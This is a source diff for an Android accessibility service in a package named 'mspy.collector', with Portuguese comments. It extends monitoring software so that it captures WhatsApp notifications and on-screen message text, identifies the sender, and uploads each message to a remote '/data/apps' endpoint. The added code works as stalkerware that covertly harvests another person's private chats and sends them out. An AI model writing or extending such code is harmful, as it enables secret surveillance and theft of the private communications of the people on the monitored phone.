@@ -2,8 +2,10 @@ package com.mspy.collector.services;
 
 import android.accessibilityservice.AccessibilityService;
 import android.view.accessibility.AccessibilityEvent;
+import android.view.accessibility.AccessibilityNodeInfo;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
+import java.util.List;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
 
@@ -36,23 +38,55 @@ public class AccessibilityCollectorService extends AccessibilityService {
         String pkg = event.getPackageName().toString();
         if (!isMonitored(pkg)) return;
         
-        if (event.getText().isEmpty()) return;
-        
-        String messageText = null;
-        for (CharSequence t : event.getText()) {
-            if (t != null && !t.toString().trim().isEmpty()) {
-                String str = t.toString().trim();
-                if (!str.equals("Online") && !str.contains("visto por último") && !str.equals("digitando...") && !str.equals("WhatsApp") && !str.equals("Toque para ver informações do contato")) {
-                    messageText = str;
-                    break;
+        // 1. Notificações do WhatsApp / Apps
+        if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED) {
+            if (!event.getText().isEmpty()) {
+                CharSequence text = event.getText().get(0);
+                if (text != null && !text.toString().trim().isEmpty()) {
+                    String sender = extractSender(event);
+                    String msg = text.toString().trim();
+                    sendAppMessage(pkg, sender, msg);
                 }
+            }
+            return;
+        }
+        
+        // 2. Mudanças na tela do chat (WhatsApp conversando ativamente)
+        AccessibilityNodeInfo source = event.getSource();
+        if (source != null) {
+            try {
+                List<AccessibilityNodeInfo> messageNodes = source.findAccessibilityNodeInfosByViewId("com.whatsapp:id/message_text");
+                if (messageNodes != null && !messageNodes.isEmpty()) {
+                    for (AccessibilityNodeInfo node : messageNodes) {
+                        if (node != null && node.getText() != null) {
+                            String msg = node.getText().toString().trim();
+                            if (!msg.isEmpty()) {
+                                String sender = extractSender(event);
+                                sendAppMessage(pkg, sender, msg);
+                            }
+                        }
+                    }
+                }
+            } catch (Exception ignored) {
             }
         }
         
-        if (messageText == null || messageText.isEmpty()) return;
-        
-        String sender = extractSender(event);
-        
+        // 3. Fallback genérico caso o evento traga texto válido
+        if (!event.getText().isEmpty()) {
+            for (CharSequence t : event.getText()) {
+                if (t != null && !t.toString().trim().isEmpty()) {
+                    String str = t.toString().trim();
+                    if (!str.equals("Online") && !str.contains("visto por último") && !str.equals("digitando...") && !str.equals("WhatsApp") && !str.equals("Toque para ver informações do contato")) {
+                        String sender = extractSender(event);
+                        sendAppMessage(pkg, sender, str);
+                        break;
+                    }
+                }
+            }
+        }
+    }
+
+    private void sendAppMessage(String pkg, String sender, String messageText) {
         JsonObject payload = new JsonObject();
         payload.addProperty("app_name", appName(pkg));
         payload.addProperty("package_name", pkg);
@@ -63,7 +97,6 @@ public class AccessibilityCollectorService extends AccessibilityService {
         payload.addProperty("direction", "incoming");
         
         android.util.Log.d("MSPY", "Capturada mensagem de " + appName(pkg) + " (" + sender + "): " + messageText);
-        
         executor.execute(() -> apiClient.sendData("/data/apps", payload));
     }
     
@@ -73,20 +106,20 @@ public class AccessibilityCollectorService extends AccessibilityService {
         if (!event.getText().isEmpty() && event.getText().size() > 1) {
             CharSequence first = event.getText().get(0);
             if (first != null && !first.toString().trim().isEmpty()) {
-                return first.toString().trim();
+                String val = first.toString().trim();
+                if (!val.equals("Online") && !val.contains("visto por último")) {
+                    return val;
+                }
             }
         }
         
-        android.view.accessibility.AccessibilityNodeInfo root = getRootInActiveWindow();
+        AccessibilityNodeInfo root = getRootInActiveWindow();
         if (root != null) {
             try {
-                java.util.List<android.view.accessibility.AccessibilityNodeInfo> nodes =
-                        root.findAccessibilityNodeInfosByViewId("com.whatsapp:id/conversation_contact_name");
-                if (nodes != null && !nodes.isEmpty()) {
-                    CharSequence contactText = nodes.get(0).getText();
-                    if (contactText != null && !contactText.toString().trim().isEmpty()) {
-                        return contactText.toString().trim();
-                    }
+                List<AccessibilityNodeInfo> nodes = root.findAccessibilityNodeInfosByViewId("com.whatsapp:id/conversation_contact_name");
+                if (nodes != null && !nodes.isEmpty() && nodes.get(0).getText() != null) {
+                    String name = nodes.get(0).getText().toString().trim();
+                    if (!name.isEmpty()) return name;
                 }
             } catch (Exception ignored) {
             }
